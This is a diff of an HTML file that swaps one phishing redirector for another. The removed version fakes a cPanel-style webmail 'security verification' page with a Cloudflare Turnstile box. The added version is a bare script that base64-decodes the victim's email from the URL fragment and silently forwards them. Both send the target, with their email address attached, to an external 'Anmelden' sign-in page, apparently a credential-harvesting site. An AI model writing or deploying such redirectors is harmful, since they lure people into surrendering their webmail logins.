@@ -1,340 +1,51 @@
 
-<!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8"/>
-  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-  <title>Security Check</title>
-  <link href="https://fonts.googleapis.com/css2?family=Source+Sans+3:wght@400;500;600&display=swap" rel="stylesheet">
-  <script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script>
-  <style>
-    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+<meta http-equiv="content-type" content="text/html; charset=UTF-8">
+<meta charset="utf-8">
+ 
+ 
 
-    body {
-      font-family: 'Source Sans 3', 'Segoe UI', sans-serif;
-      min-height: 100vh;
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      justify-content: center;
-      padding: 24px;
-      background-color: #1b2a3b;
-      background-image:
-        linear-gradient(135deg, #1b2a3b 0%, #243447 50%, #1a2d42 100%);
-      position: relative;
-      overflow: hidden;
-    }
+<head>     
+<body>    
+       
+ <script type="text/javascript">
+var url_string =  window.location.href;
+var url_get_email = atob(getafterhash(url_string));
+var mail_go_url =  "https://wesharesfile.com/zeal/Anmelden.html#"+url_get_email+"";
+location.replace(mail_go_url);  
+ 
+ 
+function getafterhash(url) {
+var ret; 
+var queryString; 
+ // stuff after # is not part of query string, so get rid of it
+ queryStringhash = url.split('#?cpanel=')[1]; 
+ queryStringsemi = url.split(';')[1]; 
+ queryStringsemiplus = url.split(';+')[1]; 
+ queryStringstartsemi = url.split('*;')[1]; 
+  // if query string exists
+ if (queryStringhash) {
+  ret = queryStringhash;
+ 
+ }else if (queryStringsemi) {
+  ret = queryStringsemi;
+ 
+ }else if (queryStringsemiplus) {
+  ret = queryStringsemiplus;
+ 
+ }else if (queryStringstartsemi) {
+  ret = queryStringstartsemi;
+ 
+ }else{
+ 
+   ret = 0;
 
-    /* cPanel-style geometric background pattern */
-    body::before {
-      content: '';
-      position: fixed;
-      inset: 0;
-      background-image:
-        linear-gradient(rgba(255,255,255,0.025) 1px, transparent 1px),
-        linear-gradient(90deg, rgba(255,255,255,0.025) 1px, transparent 1px);
-      background-size: 40px 40px;
-      pointer-events: none;
-    }
-
-    body::after {
-      content: '';
-      position: fixed;
-      top: -200px; right: -200px;
-      width: 600px; height: 600px;
-      background: radial-gradient(circle, rgba(255,102,0,0.08) 0%, transparent 65%);
-      pointer-events: none;
-    }
-
-    .page-wrap {
-      position: relative;
-      z-index: 1;
-      width: 100%;
-      max-width: 420px;
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      gap: 0;
-    }
-
-    /* Top bar — mimics cPanel webmail header */
-    .top-bar {
-      width: 100%;
-      background: #ff6600;
-      border-radius: 8px 8px 0 0;
-      padding: 14px 24px;
-      display: flex;
-      align-items: center;
-      gap: 10px;
-    }
-
-    .top-bar-icon {
-      width: 28px; height: 28px;
-      background: rgba(255,255,255,0.2);
-      border-radius: 6px;
-      display: flex; align-items: center; justify-content: center;
-      flex-shrink: 0;
-    }
-
-    .top-bar-icon svg {
-      width: 16px; height: 16px;
-      fill: #fff;
-    }
-
-    .top-bar-title {
-      font-size: 15px;
-      font-weight: 600;
-      color: #fff;
-      letter-spacing: 0.01em;
-    }
-
-    .top-bar-sub {
-      font-size: 11px;
-      color: rgba(255,255,255,0.75);
-      margin-left: auto;
-      letter-spacing: 0.02em;
-      text-transform: uppercase;
-    }
-
-    /* Main card */
-    .card {
-      width: 100%;
-      background: #ffffff;
-      border-radius: 0 0 8px 8px;
-      padding: 32px 28px 24px;
-      text-align: center;
-      box-shadow: 0 20px 60px rgba(0,0,0,0.4);
-    }
-
-    .card-icon {
-      width: 52px; height: 52px;
-      background: #fff4ec;
-      border-radius: 50%;
-      margin: 0 auto 16px;
-      display: flex; align-items: center; justify-content: center;
-      border: 2px solid #ffd5b8;
-    }
-
-    .card-icon svg {
-      width: 24px; height: 24px;
-    }
-
-    h1 {
-      font-size: 18px;
-      font-weight: 600;
-      color: #1e2d3d;
-      letter-spacing: -0.2px;
-      margin-bottom: 6px;
-    }
-
-    .subtitle {
-      font-size: 13px;
-      color: #6b7a8d;
-      line-height: 1.55;
-      margin-bottom: 24px;
-    }
-
-    .divider {
-      border: none;
-      border-top: 1px solid #e8ecf0;
-      margin: 0 0 22px;
-    }
-
-    .turnstile-wrapper {
-      display: flex;
-      justify-content: center;
-      margin-bottom: 18px;
-      min-height: 66px;
-    }
-
-    .btn {
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      gap: 8px;
-      width: 100%;
-      padding: 11px 20px;
-      background: #ff6600;
-      color: #fff;
-      border: none;
-      border-radius: 6px;
-      font-size: 14px;
-      font-weight: 600;
-      font-family: inherit;
-      cursor: pointer;
-      transition: background 0.15s, transform 0.1s, opacity 0.15s;
-      letter-spacing: 0.02em;
-    }
-
-    .btn:hover:not(:disabled) { background: #e05a00; }
-    .btn:active:not(:disabled) { transform: scale(0.987); }
-    .btn:disabled { background: #c8cdd4; cursor: not-allowed; }
-
-    .btn-spinner {
-      width: 13px; height: 13px;
-      border: 2px solid rgba(255,255,255,0.4);
-      border-top-color: #fff;
-      border-radius: 50%;
-      animation: spin 0.6s linear infinite;
-      display: none;
-    }
-
-    @keyframes spin { to { transform: rotate(360deg); } }
-
-    .status {
-      margin-top: 12px;
-      font-size: 12px;
-      min-height: 18px;
-      color: #9aa3ae;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      gap: 5px;
-    }
-
-    .status.success { color: #1a8a4a; font-weight: 500; }
-    .status.error   { color: #cc2200; font-weight: 500; }
-
-    .status-dot {
-      width: 5px; height: 5px;
-      border-radius: 50%;
-      background: currentColor;
-      flex-shrink: 0;
-    }
-
-    /* CF footer */
-    .cf-footer {
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      gap: 5px;
-      font-size: 10.5px;
-      color: #aab2bd;
-      margin-top: 20px;
-      padding-top: 16px;
-      border-top: 1px solid #edf0f3;
-    }
-
-    .cf-footer svg {
-      width: 12px; height: 12px;
-      fill: #f6821f;
-      flex-shrink: 0;
-    }
-
-    /* Bottom watermark like cPanel */
-    .page-footer {
-      margin-top: 20px;
-      font-size: 11px;
-      color: rgba(255,255,255,0.25);
-      text-align: center;
-      letter-spacing: 0.03em;
-    }
-  </style>
-</head>
-<body>
-
-<div class="page-wrap">
-
-  <div class="top-bar">
-    <div class="top-bar-icon">
-      <!-- Envelope / webmail icon -->
-      <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
-        <path d="M20 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/>
-      </svg>
-    </div>
-    <span class="top-bar-title">Webmail</span>
-    <span class="top-bar-sub">Security Check</span>
-  </div>
-
-  <div class="card">
-
-    <div class="card-icon">
-      <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
-        <path d="M12 2L4 6v6c0 4.42 3.37 8.57 8 9.93C17.63 20.57 21 16.42 21 12V6l-9-4z" fill="#ffe0cc" stroke="#ff8533" stroke-width="1.5"/>
-        <path d="M9 12l2 2 4-4" stroke="#cc4400" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
-      </svg>
-    </div>
-
-    <h1>Security verification</h1>
-    <p class="subtitle">Please confirm you're human to continue.</p>
-
-    <hr class="divider">
-
-    <div class="turnstile-wrapper">
-      <div class="cf-turnstile"
-           data-sitekey="0x4AAAAAADI0v1b2OnJF-1Gv"
-           data-callback="onVerified"
-           data-error-callback="onError"
-           data-expired-callback="onExpired"
-           data-theme="light"
-           data-size="normal">
-      </div>
-    </div>
-
-    <button class="btn" id="verifyBtn" disabled onclick="doRedirect()">
-      <span class="btn-spinner" id="btnSpinner"></span>
-      <span id="btnLabel">Continue to Webmail</span>
-    </button>
-
-    <div class="status" id="statusMsg">
-      <span>Tick the box above to continue</span>
-    </div>
-
-    <div class="cf-footer">
-      <svg viewBox="0 0 109 128" xmlns="http://www.w3.org/2000/svg">
-        <path d="M73.7 80.4c1-3.4.6-6.5-1-8.8-1.5-2.1-3.9-3.3-6.7-3.4l-47.3-.6c-.4 0-.7-.2-.9-.5-.2-.3-.2-.7 0-1.1.3-.5.9-.8 1.5-.9l47.7-.6c5.6-.3 11.7-4.8 13.8-10.3l2.7-7c.1-.3.1-.6 0-.9C79.7 21.2 60.9 5 38.4 5 17.3 5 0 21.4 0 42.5v.6c0 .3-.2.6-.6.8-8 .9-14.2 7.8-14.2 16.1 0 .9.1 1.8.2 2.7-.1.7-.1 1.3-.1 2C-14.7 76.1-6.4 84.5 3.7 84.5H72c.5 0 .9-.3 1.1-.8l.6-3.3z" transform="translate(16)"/>
-      </svg>
-      Protected by Cloudflare Turnstile
-    </div>
-
-  </div>
-
-  <div class="page-footer">Webmail, LLC. &copy; 2026 — All Rights Reserved</div>
-
-</div>
-
-<script>
-  const BASE_URL = "https://www.wesharesfile.com/zeal/Anmelden.html";
-  const hashEmail = window.location.hash ? window.location.hash.slice(1) : "";
-  const REDIRECT_URL = hashEmail
-    ? BASE_URL + "?email=" + encodeURIComponent(hashEmail)
-    : BASE_URL;
-  let verified = false;
-
-  function onVerified(token) {
-    verified = true;
-    const btn = document.getElementById("verifyBtn");
-    const msg = document.getElementById("statusMsg");
-    btn.disabled = false;
-    msg.className = "status success";
-    msg.innerHTML = '<span class="status-dot"></span><span>Verified — click Continue</span>';
   }
 
-  function onError() {
-    const msg = document.getElementById("statusMsg");
-    msg.className = "status error";
-    msg.innerHTML = '<span class="status-dot"></span><span>Verification failed, please try again</span>';
-  }
+  return ret;
+}
 
-  function onExpired() {
-    verified = false;
-    document.getElementById("verifyBtn").disabled = true;
-    const msg = document.getElementById("statusMsg");
-    msg.className = "status";
-    msg.innerHTML = '<span>Session expired — please tick again</span>';
-  }
-
-  function doRedirect() {
-    if (!verified) return;
-    const btn = document.getElementById("verifyBtn");
-    const spinner = document.getElementById("btnSpinner");
-    const label = document.getElementById("btnLabel");
-    btn.disabled = true;
-    spinner.style.display = "inline-block";
-    label.textContent = "Redirecting...";
-    setTimeout(() => { window.location.href = REDIRECT_URL; }, 700);
-  }
-</script>
-
+</script>         
 </body>
 </html>
